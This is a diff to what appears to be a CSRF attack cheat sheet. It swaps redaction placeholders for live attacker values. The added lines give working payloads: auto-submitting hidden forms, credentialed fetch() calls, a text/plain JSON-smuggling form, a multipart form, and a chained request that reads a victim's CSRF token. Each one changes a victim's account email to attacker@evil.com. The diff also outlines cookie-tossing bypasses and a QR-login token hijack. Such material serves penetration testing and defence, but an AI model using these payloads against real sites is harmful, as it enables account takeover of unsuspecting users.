@@ -68,14 +68,14 @@ Set-Cookie: csrf=ATTACKER_CONTROLLED
 ```
 → Same token across all users/sessions
 → Token = base64(username) or md5(session_id) → reversible
-→ Token = <REDACTED> → predictable
+→ Token = timestamp → predictable
 ```
 
 ### Double Submit Cookie Pattern (broken if subdomain trusted)
 ```
 If attacker can write cookies for .target.com from subdomain XSS or cookie tossing:
 → Set csrf_cookie=CONTROLLED on .target.com
-→ Submit request with X-CSRF-Token: <REDACTED>
+→ Submit request with X-CSRF-Token: CONTROLLED
 → Server checks header == cookie → match → bypass
 ```
 
@@ -113,8 +113,8 @@ Chrome has a 2-minute exception where Lax cookies ARE sent on cross-site POSTs i
 <html>
 <body>
 <form id="csrf" action="https://target.com/account/email/change" method="POST">
-  <input type="hidden" name="email" value="<EMAIL-REDACTED>">
-  <input type="hidden" name="confirm_email" value="<EMAIL-REDACTED>">
+  <input type="hidden" name="email" value="attacker@evil.com">
+  <input type="hidden" name="confirm_email" value="attacker@evil.com">
 </form>
 <script>document.getElementById('csrf').submit();</script>
 </body>
@@ -159,7 +159,7 @@ fetch('https://target.com/api/v1/change-email', {
   method: 'POST',
   credentials: 'include',
   headers: {'Content-Type': 'application/json'},
-  body: JSON.stringify({email: '<EMAIL-REDACTED>'})
+  body: JSON.stringify({email: 'attacker@evil.com'})
 });
 ```
 **Requires**: `Access-Control-Allow-Origin: https://attacker.com` AND `Access-Control-Allow-Credentials: true`
@@ -170,10 +170,10 @@ Can't do proper JSON CSRF from HTML form (forms can only send `application/x-www
 **Trick — Content-Type Downgrade**: If server processes `text/plain` body as JSON:
 ```html
 <form enctype="text/plain" method="POST" action="https://target.com/api">
-  <input name='{"email":"<EMAIL-REDACTED>","ignore":"' value='"}'>
+  <input name='{"email":"attacker@evil.com","ignore":"' value='"}'>
 </form>
 ```
-Resulting body: `{"email":"<EMAIL-REDACTED>","ignore":"="}`
+Resulting body: `{"email":"attacker@evil.com","ignore":"="}`
 
 ---
 
@@ -182,7 +182,7 @@ Resulting body: `{"email":"<EMAIL-REDACTED>","ignore":"="}`
 When changing `Content-Type` from `application/json` to `multipart/form-data` and request still works:
 ```html
 <form method="POST" action="https://target.com/api/update" enctype="multipart/form-data">
-  <input name="email" value="<EMAIL-REDACTED>">
+  <input name="email" value="attacker@evil.com">
 </form>
 ```
 
@@ -329,7 +329,7 @@ setTimeout(() => {
     const form = document.createElement('form');
     form.method = 'POST';
     form.action = 'https://target.com/account/change-email';
-    form.innerHTML = '<input name="email" value="<EMAIL-REDACTED>">';
+    form.innerHTML = '<input name="email" value="attacker@evil.com">';
     document.body.appendChild(form);
     form.submit();
 }, 5000);
@@ -438,7 +438,7 @@ fetch('https://target.com/api/profile', {credentials: 'include'})
               'Content-Type': 'application/json',
               'X-CSRF-Token': data.csrf_token
           },
-          body: JSON.stringify({email: '<EMAIL-REDACTED>'})
+          body: JSON.stringify({email: 'attacker@evil.com'})
       });
   });
 ```
@@ -531,7 +531,7 @@ When CSRF protections are solid but `X-Frame-Options` / `frame-ancestors` is mis
 
 - 登录页有二维码 / 「用 App 扫码」
 - 不登录调生成接口，回包里有 `token`（或 ticket / scene / sid），常带过期时间
-- 同一站还有登录 URL 吃 query：`/login?token=<REDACTED> 之类
+- 同一站还有登录 URL 吃 query：`/login?token=`、`?ticket=`、`agentType=` 之类
 
 ### 18.2 链怎么穿（两边浏览器）
 
